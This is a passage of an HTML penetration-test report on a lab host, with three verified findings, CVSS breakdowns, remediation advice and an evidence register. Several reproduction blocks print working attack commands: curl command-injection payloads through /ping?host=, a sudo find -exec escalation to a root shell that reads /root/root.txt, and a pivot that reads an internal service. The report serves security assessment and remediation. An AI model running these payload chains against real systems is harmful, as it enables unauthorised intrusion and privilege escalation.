+<h3>Business impact</h3><p>Impact is reported only where the operator recorded it on a finding; severity bands follow CVSS v3.1. Critical and high findings are the first remediation priority because they are the most likely to affect confidentiality, integrity or availability of the assets in scope.</p>
+</section>
+<section id="compliance" class="report-section major">
+<h2>Compliance Mapping</h2>
+<p>OWASP Top 10 2021 family distribution across the recorded findings.</p>
+<h3 id="owasp-checklist">OWASP Top 10 2021 checklist</h3>
+<p class="tag">Status is derived from recorded coverage and finding tags only. A family is shown as not applicable only when the engagement data says so.</p>
+<div class="table-wrap" role="region" aria-label="OWASP Top 10 2021 checklist" tabindex="0"><table class="data-table owasp-table"><caption>OWASP Top 10 2021 checklist</caption><thead><tr><th scope="col">Family</th><th scope="col">Title</th><th scope="col">Count</th><th scope="col">Status</th><th scope="col">Distribution</th></tr></thead><tbody><tr><td data-label="Family">A01</td><td data-label="Title">Broken Access Control</td><td data-label="Count">1</td><td data-label="Status"><span class="status-tag tested">Tested</span></td><td data-label="Distribution"><span class="data-bar sev-info" role="img" aria-label="33%"><span style="width:33%"></span></span></td></tr><tr><td data-label="Family">A02</td><td data-label="Title">Cryptographic Failures</td><td data-label="Count">0</td><td data-label="Status"><span class="status-tag tested">Tested</span></td><td data-label="Distribution"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Family">A03</td><td data-label="Title">Injection</td><td data-label="Count">1</td><td data-label="Status"><span class="status-tag tested">Tested</span></td><td data-label="Distribution"><span class="data-bar sev-info" role="img" aria-label="33%"><span style="width:33%"></span></span></td></tr><tr><td data-label="Family">A04</td><td data-label="Title">Insecure Design</td><td data-label="Count">0</td><td data-label="Status"><span class="status-tag tested">Tested</span></td><td data-label="Distribution"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Family">A05</td><td data-label="Title">Security Misconfiguration</td><td data-label="Count">1</td><td data-label="Status"><span class="status-tag tested">Tested</span></td><td data-label="Distribution"><span class="data-bar sev-info" role="img" aria-label="33%"><span style="width:33%"></span></span></td></tr><tr><td data-label="Family">A06</td><td data-label="Title">Vulnerable and Outdated Components</td><td data-label="Count">0</td><td data-label="Status"><span class="status-tag tested">Tested</span></td><td data-label="Distribution"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Family">A07</td><td data-label="Title">Identification and Authentication Failures</td><td data-label="Count">0</td><td data-label="Status"><span class="status-tag tested">Tested</span></td><td data-label="Distribution"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Family">A08</td><td data-label="Title">Software and Data Integrity Failures</td><td data-label="Count">0</td><td data-label="Status"><span class="status-tag tested">Tested</span></td><td data-label="Distribution"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Family">A09</td><td data-label="Title">Security Logging and Monitoring Failures</td><td data-label="Count">0</td><td data-label="Status"><span class="status-tag tested">Tested</span></td><td data-label="Distribution"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Family">A10</td><td data-label="Title">Server-Side Request Forgery (SSRF)</td><td data-label="Count">0</td><td data-label="Status"><span class="status-tag tested">Tested</span></td><td data-label="Distribution"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr></tbody></table></div>
+<h3>OWASP Top 10 2021 — Findings</h3><div class="owasp-row"><div class="coverage-row">
+<span class="coverage-label">A01 — Broken Access Control</span>
+<span class="coverage-value">1</span>
+<span class="bar" role="img" aria-label="A01 — Broken Access Control: 1"><span style="width:33%"></span></span></div></div><div class="owasp-row"><div class="coverage-row">
+<span class="coverage-label">A02 — Cryptographic Failures</span>
+<span class="coverage-value">0</span>
+<span class="bar" role="img" aria-label="A02 — Cryptographic Failures: 0"><span style="width:0%"></span></span></div></div><div class="owasp-row"><div class="coverage-row">
+<span class="coverage-label">A03 — Injection</span>
+<span class="coverage-value">1</span>
+<span class="bar" role="img" aria-label="A03 — Injection: 1"><span style="width:33%"></span></span></div></div><div class="owasp-row"><div class="coverage-row">
+<span class="coverage-label">A04 — Insecure Design</span>
+<span class="coverage-value">0</span>
+<span class="bar" role="img" aria-label="A04 — Insecure Design: 0"><span style="width:0%"></span></span></div></div><div class="owasp-row"><div class="coverage-row">
+<span class="coverage-label">A05 — Security Misconfiguration</span>
+<span class="coverage-value">1</span>
+<span class="bar" role="img" aria-label="A05 — Security Misconfiguration: 1"><span style="width:33%"></span></span></div></div><div class="owasp-row"><div class="coverage-row">
+<span class="coverage-label">A06 — Vulnerable and Outdated Components</span>
+<span class="coverage-value">0</span>
+<span class="bar" role="img" aria-label="A06 — Vulnerable and Outdated Components: 0"><span style="width:0%"></span></span></div></div><div class="owasp-row"><div class="coverage-row">
+<span class="coverage-label">A07 — Identification and Authentication Failures</span>
+<span class="coverage-value">0</span>
+<span class="bar" role="img" aria-label="A07 — Identification and Authentication Failures: 0"><span style="width:0%"></span></span></div></div><div class="owasp-row"><div class="coverage-row">
+<span class="coverage-label">A08 — Software and Data Integrity Failures</span>
+<span class="coverage-value">0</span>
+<span class="bar" role="img" aria-label="A08 — Software and Data Integrity Failures: 0"><span style="width:0%"></span></span></div></div><div class="owasp-row"><div class="coverage-row">
+<span class="coverage-label">A09 — Security Logging and Monitoring Failures</span>
+<span class="coverage-value">0</span>
+<span class="bar" role="img" aria-label="A09 — Security Logging and Monitoring Failures: 0"><span style="width:0%"></span></span></div></div><div class="owasp-row"><div class="coverage-row">
+<span class="coverage-label">A10 — Server-Side Request Forgery (SSRF)</span>
+<span class="coverage-value">0</span>
+<span class="bar" role="img" aria-label="A10 — Server-Side Request Forgery (SSRF): 0"><span style="width:0%"></span></span></div></div><p class="tag">Families with no findings are shown with a zero count.</p>
+<h3>PCI DSS v4.0 / ISO/IEC 27001:2022</h3><p>PCI DSS and ISO/IEC 27001 control hints are derived from finding tags only; they are not a certification statement.</p><p class="tag">No PCI DSS or ISO 27001 control tags were recorded on findings.</p>
+<p class="tag">WSTG checks recorded as tested: 3.</p>
+</section>
+<section id="findings" class="report-section major">
+<h2>Findings</h2>
+<p>3 findings were recorded, of which 0 include exploitation evidence.</p>
+<div class="badges"><span class="badge">Total: 3</span><span class="badge ok">3 verified</span><span class="badge tone-critical">0 exploited</span></div>
+<h3 id="findings-register">Findings register</h3>
+<p class="tag">The register is ordered by severity and CVSS score.</p><div class="table-wrap" role="region" aria-label="Findings register" tabindex="0"><table class="data-table findings-register"><caption>Findings register</caption><thead><tr><th scope="col">ID</th><th scope="col">Severity</th><th scope="col">CVSS score</th><th scope="col">Asset</th><th scope="col">Status</th><th scope="col">Title</th></tr></thead><tbody><tr><td data-label="ID">nd_mwyze8zm0faaxk</td><td data-label="Severity"><span class="badge sev-critical"><span class="sev-dot" aria-hidden="true"></span>Critical</span></td><td data-label="CVSS score">9.8</td><td data-label="Asset">http://192.168.100.101:8081/ping</td><td data-label="Status">Verified</td><td data-label="Title">OS command injection in /ping?host= (unauthenticated RCE)</td></tr><tr><td data-label="ID">nd_mwyzfk7s06tu9p</td><td data-label="Severity"><span class="badge sev-high"><span class="sev-dot" aria-hidden="true"></span>High</span></td><td data-label="CVSS score">7.8</td><td data-label="Asset">host entry (192.168.100.101)</td><td data-label="Status">Verified</td><td data-label="Title">Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</td></tr><tr><td data-label="ID">nd_mwyzg3be176uvu</td><td data-label="Severity"><span class="badge sev-medium"><span class="sev-dot" aria-hidden="true"></span>Medium</span></td><td data-label="CVSS score">4.9</td><td data-label="Asset">http://192.168.100.101:8081/ping (pivot host entry)</td><td data-label="Status">Verified</td><td data-label="Title">Internal service exposure via command-injection pivot to internal:8080</td></tr></tbody></table></div>
+<h3 id="findings-detail">Finding detail</h3><article class="finding sev-critical" id="finding-nd_mwyze8zm0faaxk" aria-labelledby="finding-nd_mwyze8zm0faaxk-title">
+<header class="finding-head">
+<p class="finding-id">nd_mwyze8zm0faaxk</p>
+<h3 id="finding-nd_mwyze8zm0faaxk-title">OS command injection in /ping?host= (unauthenticated RCE)</h3>
+<div class="badges"><span class="badge sev-critical"><span class="sev-dot" aria-hidden="true"></span>Critical</span><span class="badge">CVSS 9.8</span><span class="badge priority">P1</span><span class="badge status">Verified</span></div>
+</header>
+<dl class="meta-grid"><div><dt>Asset</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Endpoint</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Phase</dt><dd>Vulnerability analysis</dd></div><div><dt>Status</dt><dd>Verified</dd></div><div><dt>Remediation priority</dt><dd>P1 · 24 hours</dd></div><div><dt>Confidence</dt><dd>70%</dd></div><div><dt>CWE</dt><dd>CWE-78</dd></div><div><dt>OWASP Top 10</dt><dd>A03</dd></div><div><dt>WSTG</dt><dd>WSTG-INPV-12</dd></div><div class="mono"><dt>Tool run</dt><dd>run_mwyzdi6pmbw5yw</dd></div><div><dt>Linked evidence</dt><dd>2</dd></div><div><dt></dt><dd>Open</dd></div></dl>
+<details class="cvss-breakdown" open>
+<summary>CVSS vector breakdown <span class="tag">CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H</span></summary>
+<dl class="cvss-grid"><div><dt>Attack Vector</dt><dd>Network <code>N</code></dd></div><div><dt>Attack Complexity</dt><dd>Low <code>L</code></dd></div><div><dt>Privileges Required</dt><dd>None <code>N</code></dd></div><div><dt>User Interaction</dt><dd>None <code>N</code></dd></div><div><dt>Scope</dt><dd>Unchanged <code>U</code></dd></div><div><dt>Confidentiality</dt><dd>High <code>H</code></dd></div><div><dt>Integrity</dt><dd>High <code>H</code></dd></div><div><dt>Availability</dt><dd>High <code>H</code></dd></div></dl>
+<p class="tag">Metric values are decoded from the recorded CVSS v3.1 vector. No metric is inferred when the vector is absent.</p>
+</details>
+<h4>Observation</h4><p>The lab entry endpoint /ping passes the host parameter to a shell without sanitisation. Semicolon-chained commands execute as the web service user (uid=1000 support) on host &quot;entry&quot;. The root page even documents the parameter as &quot;executes &lt;value&gt; in a shell (COMMAND INJECTION)&quot;. Unauthenticated and network reachable.</p>
+
+<h4>Reproduction</h4><div class="evidence-block"><pre><code>$ curl -sS --get --data-urlencode host=127.0.0.1;id;hostname --max-time 15 http://192.168.100.101:8081/ping</code></pre>
+<pre><code>Request (curl): curl -sS --get --data-urlencode &#39;host=127.0.0.1;id;hostname&#39; http://192.168.100.101:8081/ping
+Response: exit=0 / uid=1000(support) gid=1000(support) groups=1000(support) / entry / [stderr] /bin/sh: 127.0.0.1: not found
+Evidence id ev_mwyzdidl_3sfs8voo83 (run_mwyzdi6pmbw5yw).</code></pre></div>
+<p class="tag">Tool run: run_mwyzdi6pmbw5yw · Exit code: 0 · Target: http://192.168.100.101:8081/ping</p>
+<h4>Remediation</h4><p>Never interpolate user input into a shell. Use an allow-list of hosts and a direct exec of the ping binary with argument arrays (no shell=True), or better an in-process ICMP/TCP check. Add authn/authz on the endpoint, disable the diagnostic in production, and log/alert on metacharacters.</p>
+
+<h4>References</h4><ul class="reference-list"><li><a href="https://cwe.mitre.org/data/definitions/78.html" rel="noreferrer noopener">CWE-78 — MITRE Common Weakness Enumeration</a></li><li><a href="https://owasp.org/Top10/A03_2021-Injection/" rel="noreferrer noopener">OWASP Top 10 A03:2021 — Injection</a></li><li><a href="https://owasp.org/www-project-web-security-testing-guide/v42/" rel="noreferrer noopener">OWASP WSTG WSTG-INPV-12</a></li></ul>
+</article>
+<article class="finding sev-high" id="finding-nd_mwyzfk7s06tu9p" aria-labelledby="finding-nd_mwyzfk7s06tu9p-title">
+<header class="finding-head">
+<p class="finding-id">nd_mwyzfk7s06tu9p</p>
+<h3 id="finding-nd_mwyzfk7s06tu9p-title">Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</h3>
+<div class="badges"><span class="badge sev-high"><span class="sev-dot" aria-hidden="true"></span>High</span><span class="badge">CVSS 7.8</span><span class="badge priority">P1</span><span class="badge status">Verified</span></div>
+</header>
+<dl class="meta-grid"><div><dt>Asset</dt><dd>host entry (192.168.100.101)</dd></div><div><dt>Endpoint</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Phase</dt><dd>Privilege escalation</dd></div><div><dt>Status</dt><dd>Verified</dd></div><div><dt>Remediation priority</dt><dd>P1 · 7 days</dd></div><div><dt>Confidence</dt><dd>70%</dd></div><div><dt>CWE</dt><dd>CWE-250</dd></div><div><dt>OWASP Top 10</dt><dd>A05</dd></div><div><dt>WSTG</dt><dd>WSTG-ATHN-02</dd></div><div class="mono"><dt>Tool run</dt><dd>run_mwyzfcahgyqyq6</dd></div><div><dt>Linked evidence</dt><dd>1</dd></div><div><dt></dt><dd>Open</dd></div></dl>
+<details class="cvss-breakdown" open>
+<summary>CVSS vector breakdown <span class="tag">CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H</span></summary>
+<dl class="cvss-grid"><div><dt>Attack Vector</dt><dd>Local <code>L</code></dd></div><div><dt>Attack Complexity</dt><dd>Low <code>L</code></dd></div><div><dt>Privileges Required</dt><dd>Low <code>L</code></dd></div><div><dt>User Interaction</dt><dd>None <code>N</code></dd></div><div><dt>Scope</dt><dd>Unchanged <code>U</code></dd></div><div><dt>Confidentiality</dt><dd>High <code>H</code></dd></div><div><dt>Integrity</dt><dd>High <code>H</code></dd></div><div><dt>Availability</dt><dd>High <code>H</code></dd></div></dl>
+<p class="tag">Metric values are decoded from the recorded CVSS v3.1 vector. No metric is inferred when the vector is absent.</p>
+</details>
+<h4>Observation</h4><p>The support account (uid 1000) may run /usr/bin/find as root without a password: &quot;(root) NOPASSWD: /usr/bin/find&quot;. find supports -exec, so one permitted call spawns a root shell (/bin/sh -c &#39;id; cat /root/root.txt&#39;), yielding uid=0. Classic GTFOBins sudo abuse; the rule grants effective root to any code-running compromise of the web account.</p>
+
+<h4>Reproduction</h4><div class="evidence-block"><pre><code>$ curl -sS --get --data-urlencode host=127.0.0.1;sudo -n /usr/bin/find . -maxdepth 0 -exec /bin/sh -c &#39;id; cat /root/root.txt&#39; \; --max-time 20 http://192.168.100.101:8081/ping</code></pre>
+<pre><code>sudo -n -l (run_mwyzewjgnj28b3): &quot;User support may run the following commands on entry: (root) NOPASSWD: /usr/bin/find&quot; (evidence ev_mwyzewt4_eesba50qgr).
+curl --get --data-urlencode &quot;host=127.0.0.1;sudo -n /usr/bin/find . -maxdepth 0 -exec /bin/sh -c &#39;id; cat /root/root.txt&#39; \;&quot; http://192.168.100.101:8081/ping (run_mwyzfcahgyqyq6)
+Response: uid=0(root) gid=0(root) ... / LAB{root_flag_entry_pwned} (evidence ev_mwyzfcho_mwoo5m09lq).</code></pre></div>
+<p class="tag">Tool run: run_mwyzfcahgyqyq6 · Exit code: 0 · Target: http://192.168.100.101:8081/ping</p>
+<h4>Remediation</h4><p>Remove the NOPASSWD find rule. Never allow interpreters or tools with -exec/editor escapes in sudoers; if a diagnostic is required, grant a tight wrapper script with fixed arguments. Enforce Cmnd_Alias allow-lists, log sudo, and monitor for GTFOBins patterns.</p>
+
+<h4>References</h4><ul class="reference-list"><li><a href="https://cwe.mitre.org/data/definitions/250.html" rel="noreferrer noopener">CWE-250 — MITRE Common Weakness Enumeration</a></li><li><a href="https://owasp.org/Top10/A05_2021-Security_Misconfiguration/" rel="noreferrer noopener">OWASP Top 10 A05:2021 — Security Misconfiguration</a></li><li><a href="https://owasp.org/www-project-web-security-testing-guide/v42/" rel="noreferrer noopener">OWASP WSTG WSTG-ATHN-02</a></li></ul>
+</article>
+<article class="finding sev-medium" id="finding-nd_mwyzg3be176uvu" aria-labelledby="finding-nd_mwyzg3be176uvu-title">
+<header class="finding-head">
+<p class="finding-id">nd_mwyzg3be176uvu</p>
+<h3 id="finding-nd_mwyzg3be176uvu-title">Internal service exposure via command-injection pivot to internal:8080</h3>
+<div class="badges"><span class="badge sev-medium"><span class="sev-dot" aria-hidden="true"></span>Medium</span><span class="badge">CVSS 4.9</span><span class="badge priority">P2</span><span class="badge status">Verified</span></div>
+</header>
+<dl class="meta-grid"><div><dt>Asset</dt><dd>http://192.168.100.101:8081/ping (pivot host entry)</dd></div><div><dt>Endpoint</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Phase</dt><dd>Lateral movement</dd></div><div><dt>Status</dt><dd>Verified</dd></div><div><dt>Remediation priority</dt><dd>P2 · 30 days</dd></div><div><dt>Confidence</dt><dd>70%</dd></div><div><dt>CWE</dt><dd>CWE-441</dd></div><div><dt>OWASP Top 10</dt><dd>A01</dd></div><div><dt>WSTG</dt><dd>WSTG-CONF-01</dd></div><div class="mono"><dt>Tool run</dt><dd>run_mwyzfoputgm614</dd></div><div><dt>Linked evidence</dt><dd>1</dd></div><div><dt></dt><dd>Open</dd></div></dl>
+<details class="cvss-breakdown" open>
+<summary>CVSS vector breakdown <span class="tag">CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:U/C:H/I:N/A:N</span></summary>
+<dl class="cvss-grid"><div><dt>Attack Vector</dt><dd>Network <code>N</code></dd></div><div><dt>Attack Complexity</dt><dd>Low <code>L</code></dd></div><div><dt>Privileges Required</dt><dd>High <code>H</code></dd></div><div><dt>User Interaction</dt><dd>None <code>N</code></dd></div><div><dt>Scope</dt><dd>Unchanged <code>U</code></dd></div><div><dt>Confidentiality</dt><dd>High <code>H</code></dd></div><div><dt>Integrity</dt><dd>None <code>N</code></dd></div><div><dt>Availability</dt><dd>None <code>N</code></dd></div></dl>
+<p class="tag">Metric values are decoded from the recorded CVSS v3.1 vector. No metric is inferred when the vector is absent.</p>
+</details>
+<h4>Observation</h4><p>The entry host resolves and can reach an internal-only service (internal:8080) that is not exposed externally. Once /ping gives command execution, the host becomes an unintended proxy: a single request reads http://internal:8080/flag, proving the flat network allows pivot from the DMZ entry into the internal segment. No perimeter control stops egress from the web host to internal services.</p>
+
+<h4>Reproduction</h4><div class="evidence-block"><pre><code>$ curl -sS --get --data-urlencode host=127.0.0.1;curl -sS --max-time 8 http://internal:8080/flag --max-time 20 http://192.168.100.101:8081/ping</code></pre>
+<pre><code>curl --get --data-urlencode &quot;host=127.0.0.1;curl -sS --max-time 8 http://internal:8080/flag&quot; http://192.168.100.101:8081/ping (run_mwyzfoputgm614)
+Response: exit=0 / LAB{internal_lateral_movement_flag} (evidence ev_mwyzfoww_tmhv9hae4u). Internal host not directly reachable from the assessment host.</code></pre></div>
+<p class="tag">Tool run: run_mwyzfoputgm614 · Exit code: 0 · Target: http://192.168.100.101:8081/ping</p>
+<h4>Remediation</h4><p>Segment the lab/production network so DMZ entry hosts cannot initiate arbitrary connections to internal management/service networks (deny by default egress, explicit allow-lists). Require authentication on internal services, prefer mTLS, and remove diagnostic command execution endpoints entirely so a web compromise is not a network pivot.</p>
+
+<h4>References</h4><ul class="reference-list"><li><a href="https://cwe.mitre.org/data/definitions/441.html" rel="noreferrer noopener">CWE-441 — MITRE Common Weakness Enumeration</a></li><li><a href="https://owasp.org/Top10/A01_2021-Broken_Access_Control/" rel="noreferrer noopener">OWASP Top 10 A01:2021 — Broken Access Control</a></li><li><a href="https://owasp.org/www-project-web-security-testing-guide/v42/" rel="noreferrer noopener">OWASP WSTG WSTG-CONF-01</a></li></ul>
+</article>
+<h3 id="remediation">Remediation &amp; retest plan</h3>
+<p>Priorities and targets below are recommended defaults derived from the recorded severity. They are not client-agreed SLAs unless the engagement records one.</p>
+<div class="plan-grid"><article class="plan-card sev-critical">
+<div class="plan-top"><span class="badge priority">P1</span><span class="badge sev-critical"><span class="sev-dot" aria-hidden="true"></span>Critical</span><span class="plan-sla">Recommended target: 24 hours</span></div>
+<h4>nd_mwyze8zm0faaxk — OS command injection in /ping?host= (unauthenticated RCE)</h4>
+<dl class="meta-grid"><div><dt>Recorded status</dt><dd>Verified</dd></div><div><dt>Age</dt><dd>0 days</dd></div><div><dt>Retest / closure</dt><dd>Open</dd></div><div><dt>Linked evidence</dt><dd>2</dd></div></dl>
+</article><article class="plan-card sev-high">
+<div class="plan-top"><span class="badge priority">P1</span><span class="badge sev-high"><span class="sev-dot" aria-hidden="true"></span>High</span><span class="plan-sla">Recommended target: 7 days</span></div>
+<h4>nd_mwyzfk7s06tu9p — Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</h4>
+<dl class="meta-grid"><div><dt>Recorded status</dt><dd>Verified</dd></div><div><dt>Age</dt><dd>0 days</dd></div><div><dt>Retest / closure</dt><dd>Open</dd></div><div><dt>Linked evidence</dt><dd>1</dd></div></dl>
+</article><article class="plan-card sev-medium">
+<div class="plan-top"><span class="badge priority">P2</span><span class="badge sev-medium"><span class="sev-dot" aria-hidden="true"></span>Medium</span><span class="plan-sla">Recommended target: 30 days</span></div>
+<h4>nd_mwyzg3be176uvu — Internal service exposure via command-injection pivot to internal:8080</h4>
+<dl class="meta-grid"><div><dt>Recorded status</dt><dd>Verified</dd></div><div><dt>Age</dt><dd>0 days</dd></div><div><dt>Retest / closure</dt><dd>Open</dd></div><div><dt>Linked evidence</dt><dd>1</dd></div></dl>
+</article></div>
+<p class="tag">Recommended target: critical 24 hours, high 7 days, medium 30 days, low 90 days, informational next review. The recorded finding status is shown unchanged; no remediation state is invented.</p>
+<div class="closure-grid"><div class="closure-tile"><span>Open</span><strong>3</strong></div><div class="closure-tile"><span>Closed</span><strong>0</strong></div><div class="closure-tile"><span>Not recorded</span><strong>0</strong></div></div>
+<h3 id="retest">Retest &amp; closure</h3>
+<p>Closure is read from the recorded finding status. A finding counts as closed only when the store records a mitigated, validated, closed or false-positive status.</p>
+<div class="table-wrap" role="region" aria-label="Retest &amp; closure" tabindex="0"><table class="data-table retest-table"><caption>Retest &amp; closure</caption><thead><tr><th scope="col">ID</th><th scope="col">Title</th><th scope="col">Recorded status</th><th scope="col">Retest / closure</th><th scope="col">Linked evidence</th></tr></thead><tbody><tr><td data-label="ID">nd_mwyze8zm0faaxk</td><td data-label="Title">OS command injection in /ping?host= (unauthenticated RCE)</td><td data-label="Recorded status">Verified</td><td data-label="Retest / closure">Open</td><td data-label="Linked evidence">2</td></tr><tr><td data-label="ID">nd_mwyzfk7s06tu9p</td><td data-label="Title">Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</td><td data-label="Recorded status">Verified</td><td data-label="Retest / closure">Open</td><td data-label="Linked evidence">1</td></tr><tr><td data-label="ID">nd_mwyzg3be176uvu</td><td data-label="Title">Internal service exposure via command-injection pivot to internal:8080</td><td data-label="Recorded status">Verified</td><td data-label="Retest / closure">Open</td><td data-label="Linked evidence">1</td></tr></tbody></table></div>
+</section>
+<section id="evidence" class="report-section major">
+<h2>Evidence register</h2>
+<p>Evidence was collected during the engagement: 10 records, 10 KB total. File names and SHA-256 hashes refer to the stored artifacts in the engagement evidence vault.</p>
+<h3>Tool and scan output (9)</h3><div class="evidence-grid">
+<article class="evidence-card" data-evidence-id="ev_mwz0qays_wbj4lgy03h" id="evidence-ev_mwz0qays_wbj4lgy03h">
+<header class="evidence-head"><span class="chip">Tool output</span><h4>nuclei on http://192.168.100.101:8081/ (exit 0)</h4></header>
+<dl class="meta-grid"><div class="mono"><dt>ID</dt><dd>ev_mwz0qays_wbj4lgy03h</dd></div><div><dt>Target</dt><dd>http://192.168.100.101:8081/</dd></div><div><dt>Collected</dt><dd>2026-11-27 13:29Z</dd></div><div><dt>Bytes</dt><dd>2 KB</dd></div><div><dt>Linked findings</dt><dd>&lt;a href=&quot;#finding-nd_mwz0qays7huu5k&quot;&gt;nd_mwz0qays7huu5k&lt;/a&gt;</dd></div><div class="mono"><dt>File</dt><dd>nuclei-on-http-192-168-100-101-8081-exit-0.txt</dd></div></dl>
+<div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">c3cb42939e01282c4659803b1026687e297baaa8a8c59fdba9f7816b0762717b</code><button type="button" class="copy no-print" data-copy="c3cb42939e01282c4659803b1026687e297baaa8a8c59fdba9f7816b0762717b">Copy hash</button></div>
+
+</article>
+<article class="evidence-card" data-evidence-id="ev_mwyzg3ir_zfjgnv51rv" id="evidence-ev_mwyzg3ir_zfjgnv51rv">
+<header class="evidence-head"><span class="chip">Tool output</span><h4>curl on http://192.168.100.101:8081/ping (exit 0)</h4></header>
+<dl class="meta-grid"><div class="mono"><dt>ID</dt><dd>ev_mwyzg3ir_zfjgnv51rv</dd></div><div><dt>Target</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Collected</dt><dd>2026-11-27 12:53Z</dd></div><div><dt>Bytes</dt><dd>399 B</dd></div><div><dt>Linked findings</dt><dd>&lt;a href=&quot;#finding-nd_mwyzg3iqwtonpd&quot;&gt;nd_mwyzg3iqwtonpd&lt;/a&gt;</dd></div><div class="mono"><dt>File</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
+<div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">7d03c6a9460ee9c9b7b7cb0ad9fb167098d06d47ef8001f5d95c77f226eafca7</code><button type="button" class="copy no-print" data-copy="7d03c6a9460ee9c9b7b7cb0ad9fb167098d06d47ef8001f5d95c77f226eafca7">Copy hash</button></div>
+
+</article>
+<article class="evidence-card" data-evidence-id="ev_mwyzfoww_tmhv9hae4u" id="evidence-ev_mwyzfoww_tmhv9hae4u">
+<header class="evidence-head"><span class="chip">Tool output</span><h4>curl on http://192.168.100.101:8081/ping (exit 0)</h4></header>
+<dl class="meta-grid"><div class="mono"><dt>ID</dt><dd>ev_mwyzfoww_tmhv9hae4u</dd></div><div><dt>Target</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Collected</dt><dd>2026-11-27 12:53Z</dd></div><div><dt>Bytes</dt><dd>301 B</dd></div><div><dt>Linked findings</dt><dd>&lt;a href=&quot;#finding-nd_mwyzfowwolqx09&quot;&gt;nd_mwyzfowwolqx09&lt;/a&gt;, &lt;a href=&quot;#finding-nd_mwyzg3be176uvu&quot;&gt;nd_mwyzg3be176uvu&lt;/a&gt;</dd></div><div class="mono"><dt>File</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
+<div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">a6d0a42e3ee0a8e4a35863d4dfe2ed4ba00f4f1d847601501482e15ec18e50d1</code><button type="button" class="copy no-print" data-copy="a6d0a42e3ee0a8e4a35863d4dfe2ed4ba00f4f1d847601501482e15ec18e50d1">Copy hash</button></div>
+
+</article>
+<article class="evidence-card" data-evidence-id="ev_mwyzfcho_mwoo5m09lq" id="evidence-ev_mwyzfcho_mwoo5m09lq">
+<header class="evidence-head"><span class="chip">Tool output</span><h4>curl on http://192.168.100.101:8081/ping (exit 0)</h4></header>
+<dl class="meta-grid"><div class="mono"><dt>ID</dt><dd>ev_mwyzfcho_mwoo5m09lq</dd></div><div><dt>Target</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Collected</dt><dd>2026-11-27 12:53Z</dd></div><div><dt>Bytes</dt><dd>455 B</dd></div><div><dt>Linked findings</dt><dd>&lt;a href=&quot;#finding-nd_mwyzfchonu7tzg&quot;&gt;nd_mwyzfchonu7tzg&lt;/a&gt;, &lt;a href=&quot;#finding-nd_mwyzfk7s06tu9p&quot;&gt;nd_mwyzfk7s06tu9p&lt;/a&gt;</dd></div><div class="mono"><dt>File</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
+<div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">a8c8721b39a445b5acda19690170d4dc24c8dd82d97051a70e8d74e8b885bd56</code><button type="button" class="copy no-print" data-copy="a8c8721b39a445b5acda19690170d4dc24c8dd82d97051a70e8d74e8b885bd56">Copy hash</button></div>
+
+</article>
+<article class="evidence-card" data-evidence-id="ev_mwyzewt4_eesba50qgr" id="evidence-ev_mwyzewt4_eesba50qgr">
+<header class="evidence-head"><span class="chip">Tool output</span><h4>curl on http://192.168.100.101:8081/ping (exit 0)</h4></header>
+<dl class="meta-grid"><div class="mono"><dt>ID</dt><dd>ev_mwyzewt4_eesba50qgr</dd></div><div><dt>Target</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Collected</dt><dd>2026-11-27 12:52Z</dd></div><div><dt>Bytes</dt><dd>571 B</dd></div><div><dt>Linked findings</dt><dd>&lt;a href=&quot;#finding-nd_mwyzewt31c8txq&quot;&gt;nd_mwyzewt31c8txq&lt;/a&gt;</dd></div><div class="mono"><dt>File</dt><dd>curl-on-http-192-168-100-101-8081-ping-exit-0.txt</dd></div></dl>
+<div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">2a39802dfe97cba8fdbf1bff8a90bc9d59bf2e260e56a4523a6f3f3954e82110</code><button type="button" class="copy no-print" data-copy="2a39802dfe97cba8fdbf1bff8a90bc9d59bf2e260e56a4523a6f3f3954e82110">Copy hash</button></div>
+
+</article>
+<article class="evidence-card" data-evidence-id="ev_mwyzeqe4_m9ok1l39c6" id="evidence-ev_mwyzeqe4_m9ok1l39c6">
+<header class="evidence-head"><span class="chip">Tool output</span><h4>curl on http://192.168.100.101:8081/ping (exit 0)</h4></header>
